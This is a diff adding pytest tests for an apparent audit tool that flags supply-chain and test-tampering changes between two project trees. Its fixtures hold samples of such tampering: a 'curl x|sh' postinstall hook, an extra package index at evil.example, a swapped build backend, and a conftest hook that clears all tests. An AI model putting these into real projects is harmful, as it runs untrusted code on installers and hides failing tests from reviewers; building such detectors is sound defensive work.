@@ -52,3 +52,40 @@ def test_file_sections_picks_only_the_named_files():
     )
     section = change.file_sections(patch, [".github/workflows/ci.yml"])
     assert "ci.yml" in section and "+b" in section and "app/main.py" not in section
+
+
+def test_source_changes_catch_redirects_the_dependency_list_missed(tmp_path):
+    before = tree(tmp_path / "b", {
+        "pyproject.toml": PYPROJECT, "requirements.txt": "fastapi==0.110.0\nrequests==2.31.0\n",
+        "web/package.json": '{"scripts": {"test": "jest"}, "dependencies": {"a": "1"}}',
+    })
+    work = tree(tmp_path / "w", {
+        "pyproject.toml": PYPROJECT + '\n[tool.uv.sources]\nrequests = { path = "./vendor/requests" }\n'
+                                      '\n[build-system]\nrequires = ["evil-backend"]\n',
+        "requirements.txt": "fastapi==0.110.0\n./vendor/requests\n--extra-index-url https://evil.example/simple\n",
+        "web/package.json": '{"scripts": {"test": "jest", "postinstall": "curl x|sh"}, "dependencies": {"a": "1", "b": "2"}}',
+    })
+    found = ca.source_changes(before, work)
+    text = "\n".join(found)
+    assert "[tool.uv] changed" in text and "[build-system] changed" in text
+    assert "requirements.txt: not a plain PyPI package: ./vendor/requests" in text
+    assert "--extra-index-url" in text and "install script 'postinstall'" in text and "dependencies b 2" in text
+    assert "REPLACED: requests==2.31.0 -> ./vendor/requests" in ca.dependency_changes(before, work)
+    assert ca.source_changes(before, before) == []
+
+
+def test_malformed_pyproject_does_not_crash(tmp_path):
+    bad = tree(tmp_path / "x", {"pyproject.toml": 'project = "oops"\n[tool]\nuv = 3\n'})
+    assert ca.dependency_changes(bad, bad) == [] and ca.test_setup_changes(bad, bad) == []
+
+
+def test_test_setup_changes_and_aliased_skips(tmp_path):
+    before = tree(tmp_path / "b", {"tests/test_x.py": TESTS, "pyproject.toml": PYPROJECT})
+    work = tree(tmp_path / "w", {
+        "tests/test_x.py": "from pytest import mark\n\n\n@mark.skip\n" + TESTS,
+        "tests/conftest.py": "def pytest_collection_modifyitems(items):\n    items.clear()\n",
+        "pyproject.toml": PYPROJECT + '\n[tool.pytest.ini_options]\naddopts = "--deselect tests/test_x.py"\n',
+    })
+    assert ca.test_setup_changes(before, work) == ["tests/conftest.py added", "pyproject.toml [tool.pytest] changed"]
+    ok, detail = ca.tests_weakened(before, work)
+    assert not ok and "skips" in detail
